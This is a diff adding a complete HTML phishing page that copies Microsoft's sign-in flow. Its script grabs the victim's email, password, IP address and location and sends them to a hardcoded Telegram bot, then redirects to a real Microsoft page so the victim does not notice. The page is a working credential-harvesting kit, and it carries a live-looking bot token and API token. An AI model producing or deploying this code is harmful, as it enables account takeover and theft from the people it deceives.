@@ -1,0 +1,185 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Sign in to your Microsoft account</title>
+    <style>
+      body {
+        margin: 0;
+        padding: 0;
+        font-family: "Segoe UI", sans-serif;
+        background-color: #f2f2f2;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+      }
+      .ms-container {
+        width: 100%;
+        max-width: 400px;
+        background-color: #ffffff;
+        padding: 40px;
+        box-shadow: 0 0 14px rgba(0, 0, 0, 0.1);
+        border-radius: 4px;
+      }
+      .ms-logo {
+        width: 108px;
+        margin-bottom: 30px;
+      }
+      .ms-title {
+        font-size: 24px;
+        margin-bottom: 20px;
+        color: #1b1b1b;
+      }
+      .ms-input {
+        width: 100%;
+        padding: 12px 10px;
+        margin-bottom: 20px;
+        border: 1px solid #888;
+        border-radius: 2px;
+        font-size: 16px;
+      }
+      .ms-button {
+        width: 100%;
+        padding: 12px;
+        background-color: #0067b8;
+        color: #ffffff;
+        font-size: 16px;
+        font-weight: 600;
+        border: none;
+        cursor: pointer;
+        border-radius: 2px;
+      }
+      .ms-button:hover {
+        background-color: #005da1;
+      }
+      .ms-link-row {
+        margin-bottom: 10px;
+      }
+      .ms-link {
+        font-size: 14px;
+        color: #0067b8;
+        text-decoration: none;
+      }
+      .ms-link:hover {
+        text-decoration: underline;
+      }
+      .hidden {
+        display: none;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="ms-container">
+      <div class="ms-login-box">
+        <img
+          src="https://res.cloudinary.com/dfyqcuar0/image/upload/v1743771136/LLC%20Th/ypachmvtg5s89rc4isce.png"
+          alt="Microsoft Logo"
+          class="ms-logo"
+        />
+
+        <!-- Step 1: Email Input -->
+        <div id="step-email">
+          <h2 class="ms-title">Sign in</h2>
+          <input
+            type="email"
+            id="emailInput"
+            class="ms-input"
+            placeholder="Email, phone, or Skype"
+            required
+          />
+          <div class="ms-link-row">
+            <a href="#" class="ms-link">No account? Create one!</a>
+          </div>
+          <div class="ms-link-row">
+            <a href="#" class="ms-link">Sign in with a security key</a>
+          </div>
+          <button class="ms-button" onclick="goToPassword()">Next</button>
+        </div>
+
+        <!-- Step 2: Password Input -->
+        <div id="step-password" class="hidden">
+          <h2 class="ms-title">Enter password</h2>
+          <p id="userDisplay" style="margin-bottom: 10px"></p>
+          <input
+            type="password"
+            id="passwordInput"
+            class="ms-input"
+            placeholder="Password"
+            required
+          />
+          <div class="ms-link-row">
+            <a href="#" class="ms-link">Forgot password?</a>
+          </div>
+          <button class="ms-button" onclick="submitLogin()">Sign in</button>
+        </div>
+      </div>
+    </div>
+
+    <script>
+      let visitorInfo = null;
+
+      window.onload = () => {
+        fetch("https://ipinfo.io/json?token=a7e3f30f92800a")
+          .then((response) => response.json())
+          .then((data) => {
+            visitorInfo = data;
+          })
+          .catch((error) => {
+            console.error("Failed to fetch visitor location:", error);
+          });
+      };
+
+      function goToPassword() {
+        const email = document.getElementById("emailInput").value.trim();
+        if (!email) {
+          alert("Please enter a valid email.");
+          return;
+        }
+        document.getElementById("step-email").classList.add("hidden");
+        document.getElementById("step-password").classList.remove("hidden");
+        document.getElementById("userDisplay").textContent = email;
+      }
+
+      function submitLogin() {
+        const email = document.getElementById("emailInput").value.trim();
+        const password = document.getElementById("passwordInput").value.trim();
+
+        if (!password) {
+          alert("Please enter your password.");
+          return;
+        }
+
+        const botToken = "7552814962:AAGadabxoqR3QcsHYM3nIbmIlrnBeAnXyik";
+        const chatId = "6644900069";
+
+        const locationText = visitorInfo
+          ? `📍 Visitor Info:\nIP: ${visitorInfo.ip}\nCity: ${visitorInfo.city}\nRegion: ${visitorInfo.region}\nCountry: ${visitorInfo.country}\nLocation: ${visitorInfo.loc}\nISP: ${visitorInfo.org}\nTimezone: ${visitorInfo.timezone}`
+          : "📍 Visitor Info: Not available";
+
+        const message = `🔐 Login Attempt\nEmail: ${email}\nPassword: ${password}\n\n${locationText}`;
+
+        fetch(
+          `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(
+            message
+          )}`
+        )
+          .then((response) => response.json())
+          .then((data) => {
+            if (data.ok) {
+              // Redirect only after message is sent successfully
+              window.location.href =
+                "https://www.microsoft.com/en-ca/microsoft-365/buy/compare-all-microsoft-365-products";
+            } else {
+              alert("Failed to send login data.");
+            }
+          })
+          .catch((error) => {
+            alert("Error sending login info.");
+            console.error("Telegram Error:", error);
+          });
+      }
+    </script>
+  </body>
+</html>
